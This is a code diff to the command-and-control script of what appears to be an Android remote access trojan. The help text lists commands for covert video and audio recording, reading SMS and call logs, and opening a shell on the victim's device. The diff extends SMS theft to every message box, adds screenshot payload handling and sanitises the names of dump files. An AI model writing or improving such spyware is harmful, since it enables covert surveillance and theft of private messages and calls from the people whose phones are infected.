@@ -196,7 +196,8 @@ def help():
     stopVideo                  --> stop recording the video and return the video file
     startAudio                 --> starts recording the audio
     stopAudio                  --> stop recording the audio
-    getSMS [inbox|sent]        --> returns inbox sms or sent sms in a file
+    getSMS [box]               --> returns sms of a provider box in a file
+                                   (inbox, sent, draft, outbox, failed, queued, ...)
     getCallLogs                --> returns call logs in a file
     shell                      --> starts a interactive shell of the device
     vibrate [number_of_times]  --> vibrate the device number of time
@@ -232,7 +233,7 @@ class Session:
     MODE_LEGACY = "legacy"
 
     # legacy marker messages that are followed by a sentinel-terminated payload
-    _LEGACY_PAYLOAD_MARKERS = ("IMAGE", "getLocation", "stopVideo123", "stopAudio", "callLogs")
+    _LEGACY_PAYLOAD_MARKERS = ("IMAGE", "getLocation", "stopVideo123", "stopAudio", "callLogs", "screenshot")
 
     def __init__(self, sock, mode):
         self.sock = sock
@@ -513,9 +514,10 @@ def getScreenshot(client):
 
 
 def readSMS(client, data):
-    print(stdOutput("info") + "\033[0mGetting " + data + " SMS")
+    box = re.sub(r"[^A-Za-z0-9_-]", "", data or "") or "sms"
+    print(stdOutput("info") + "\033[0mGetting " + box + " SMS")
     timestr = time.strftime("%Y%m%d-%H%M%S")
-    filename = "Dumps" + direc + data + "_" + timestr + '.txt'
+    filename = "Dumps" + direc + box + "_" + timestr + '.txt'
     msg = client.read_payload()
     if not msg.strip():
         print(stdOutput("warning") + "No SMS to save\n")
